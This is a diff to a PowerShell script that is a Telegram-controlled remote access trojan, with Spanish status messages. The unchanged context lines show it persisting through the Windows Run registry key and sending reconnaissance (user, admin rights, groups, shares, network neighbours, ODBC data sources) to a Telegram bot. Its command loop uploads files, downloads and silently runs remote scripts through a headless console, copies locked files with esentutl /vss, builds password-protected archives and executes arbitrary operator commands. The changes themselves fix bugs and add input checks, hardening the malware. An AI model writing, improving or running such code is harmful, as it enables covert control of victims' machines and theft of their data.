@@ -12,13 +12,13 @@ try{New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name
 function T($x){$i=0;while($i -lt $x.Length){&$CU -s --max-time 60 --data-urlencode "chat_id=$c" --data-urlencode "text=$($x.Substring($i,[Math]::Min(3500,$x.Length-$i)))" "$TG$tk/sendMessage"|Out-Null;$i+=3500;Start-Sleep -m 400}}
 function G($p){&$CU -s --max-time 180 -F "chat_id=$c" -F "document=@$p" "$TG$tk/sendDocument"|Out-Null}
 function WHO{$i=[Security.Principal.WindowsIdentity]::GetCurrent();$p=New-Object Security.Principal.WindowsPrincipal($i)
-"user: $($i.Name)`nmachine: $env:COMPUTERNAME`nadmin: $($p.IsInRole('Administrators'))`nos: $([Environment]::OSVersion.VersionString)"}
+"user: $($i.Name)`nmachine: $env:COMPUTERNAME`nadmin: $($p.IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator))`nos: $([Environment]::OSVersion.VersionString)"}
 function PRIV{$i=[Security.Principal.WindowsIdentity]::GetCurrent();($i.Groups|%{try{$_.Translate([Security.Principal.NTAccount]).Value}catch{$_.Value}}) -join "`n"}
 function SH{$a=@()
 try{$a+=(Get-CimInstance Win32_Share|%{"SHARE "+$_.Name+" "+$_.Path})}catch{}
 try{$a+=(Get-SmbMapping|%{"MAP "+$_.LocalPath+" -> "+$_.RemotePath})}catch{}
 try{$a+=(Get-NetNeighbor -AddressFamily IPv4|%{"NB "+$_.IPAddress+" "+$_.LinkLayerAddress})}catch{}
-try{$a+=(Get-NetIPConfiguration|%{"IP "+$_.InterfaceAlias+" "+$_.IPv4Address.IPAddress})}catch{}
+try{$a+=(Get-NetIPConfiguration|%{if($_.IPv4Address){"IP "+$_.InterfaceAlias+" "+$_.IPv4Address.IPAddress}})}catch{}
 $a -join "`n"}
 function CFG{$a=@()
 foreach($k in 'HKLM:\SOFTWARE\ODBC\ODBC.INI','HKCU:\SOFTWARE\ODBC\ODBC.INI'){try{$a+=(Get-ChildItem $k -EA 0|%{"DSN "+$_.PSChildName})}catch{}}
@@ -56,11 +56,11 @@ if($x -eq 'pt'){T (PT);continue}
 if($x -eq 'av'){T (AV);continue}
 if($x -eq 'us'){T (US);continue}
 if($x.StartsWith('get ')){G ($x.Substring(4) -replace '"','');continue}
-if($x.StartsWith('put ')){$k=$x.Substring(4);$n=$k.IndexOf(' ');&$CU -s -o ($k.Substring($n+1) -replace '"','') $k.Substring(0,$n);T 'ok';continue}
+if($x.StartsWith('put ')){$k=$x.Substring(4);$n=$k.IndexOf(' ');if($n -lt 1){T 'uso: put url destino';continue};&$CU -s -o ($k.Substring($n+1) -replace '"','') $k.Substring(0,$n);T 'ok';continue}
 if($x.StartsWith('run ')){&$CU -s -o "$d\k.ps1" $x.Substring(4);Start-Process conhost.exe -ArgumentList "--headless -- powershell -w h -nop -c `"iex(gc '$d\k.ps1' -Raw)`"" -WindowStyle Hidden;T 'ok';continue}
-if($x.StartsWith('esent ')){$k=$x.Substring(6);$n=$k.IndexOf('|');T (esentutl /y /vss $k.Substring(0,$n) /d $k.Substring($n+1) 2>&1|Out-String);continue}
-if($x.StartsWith('zip ')){$k=$x.Substring(4);$n=$k.IndexOf('|');T (7zr.exe a "-p$($k.Substring($n+1))" -mhe=on "$($k.Substring(0,$n)).7z" $k.Substring(0,$n) 2>&1|Out-String);continue}
-if($x.StartsWith('sleep '){Start-Sleep $x.Substring(6);T 'dormi';continue}
+if($x.StartsWith('esent ')){$k=$x.Substring(6);$n=$k.IndexOf('|');if($n -lt 1){T 'uso: esent origen|destino';continue};T (esentutl /y /vss $k.Substring(0,$n) /d $k.Substring($n+1) 2>&1|Out-String);continue}
+if($x.StartsWith('zip ')){$k=$x.Substring(4);$n=$k.IndexOf('|');if($n -lt 1){T 'uso: zip archivo|clave';continue};T (7zr.exe a "-p$($k.Substring($n+1))" -mhe=on "$($k.Substring(0,$n)).7z" $k.Substring(0,$n) 2>&1|Out-String);continue}
+if($x.StartsWith('sleep ')){Start-Sleep $x.Substring(6);T 'dormi';continue}
 $y=Invoke-Expression $x 2>&1|Out-String
 if(-not $y){$y='(sin salida)'}
 T $y
